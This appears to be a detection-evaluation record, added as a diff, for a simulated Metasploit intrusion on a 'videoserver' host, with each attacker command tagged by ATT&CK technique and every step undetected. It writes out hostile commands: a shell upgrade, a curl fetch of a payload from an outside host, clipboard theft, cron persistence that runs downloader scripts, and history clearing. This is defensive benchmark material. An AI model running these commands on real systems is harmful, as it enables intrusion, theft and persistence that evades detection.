@@ -1,0 +1,204 @@
+{
+ "scenario": "scenario_6_screensharing_cron",
+ "victim": "videoserver",
+ "n_events": 14,
+ "files": [
+  {
+   "file": "/tmp/s8/data/scenario_6_screensharing_cron/scenario_6_screensharing_cron/videoserver/logs/access.log",
+   "kind": "access",
+   "events": 0
+  },
+  {
+   "file": "/tmp/s8/data/scenario_6_screensharing_cron/scenario_6_screensharing_cron/videoserver/logs/log/apache2/access.log",
+   "kind": "access",
+   "events": 0
+  },
+  {
+   "file": "/tmp/s8/data/scenario_6_screensharing_cron/scenario_6_screensharing_cron/videoserver/logs/log/apache2/other_vhosts_access.log",
+   "kind": "access",
+   "events": 0
+  },
+  {
+   "file": "/tmp/s8/data/scenario_6_screensharing_cron/scenario_6_screensharing_cron/videoserver/logs/error.log",
+   "kind": "weberror",
+   "events": 0
+  },
+  {
+   "file": "/tmp/s8/data/scenario_6_screensharing_cron/scenario_6_screensharing_cron/videoserver/logs/log/auth.log",
+   "kind": "auth",
+   "events": 14
+  }
+ ],
+ "steps": [
+  {
+   "ts": "2025-12-10T17:26:57+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "sysinfo",
+   "tech": "T1082",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:27:18+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "upload downloader.sh",
+   "tech": "T1105",
+   "tactic": "Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:27:50+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "shell",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:28:06+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "python3 -c \"import pty;pty.spawn(\\\"/bin/bash\\\")\";",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:28:22+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export SHELL=bash",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:28:39+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export TERM=xterm256-color",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:28:55+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "stty rows 38 columns 116",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:29:11+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "export DISPLAY=:0",
+   "tech": "T1059.004",
+   "tactic": "Execution",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:29:28+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "curl -o /home/judy/.local/bin/task_runner dailynews-wire.com:8082/index",
+   "tech": "T1105",
+   "tactic": "Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:29:44+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "xclip -selection clipboard -o",
+   "tech": "T1115",
+   "tactic": "Collection",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:30:01+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "chmod +x /home/judy/.local/bin/task_runner",
+   "tech": "T1222.002",
+   "tactic": "Defense Evasion",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:30:17+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "chmod +x /home/judy/downloader.sh",
+   "tech": "T1222.002",
+   "tactic": "Defense Evasion",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:30:33+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "wmctrl -l",
+   "tech": "T1010",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:30:49+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "crontab -e",
+   "tech": "T1053.003",
+   "tactic": "Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:31:38+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "*/10 * * * * /home/judy/downloader.sh",
+   "tech": "T1053.003",
+   "tactic": "Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:32:27+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "*/5 * * * * /bin/bash -c /home/judy/.index",
+   "tech": "T1053.003",
+   "tactic": "Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:33:00+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": ":wq! ",
+   "tech": "T1053.003",
+   "tactic": "Persistence",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2025-12-10T17:33:16+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "history -c",
+   "tech": "T1070.003",
+   "tactic": "Defense Evasion",
+   "rules": [],
+   "visible": false
+  }
+ ],
+ "flag_before_attack": 0,
+ "flag_before_attack_rules": [],
+ "summary": {
+  "steps": 18,
+  "detected": 0,
+  "visible": 0,
+  "visible_detected": 0
+ }
+}
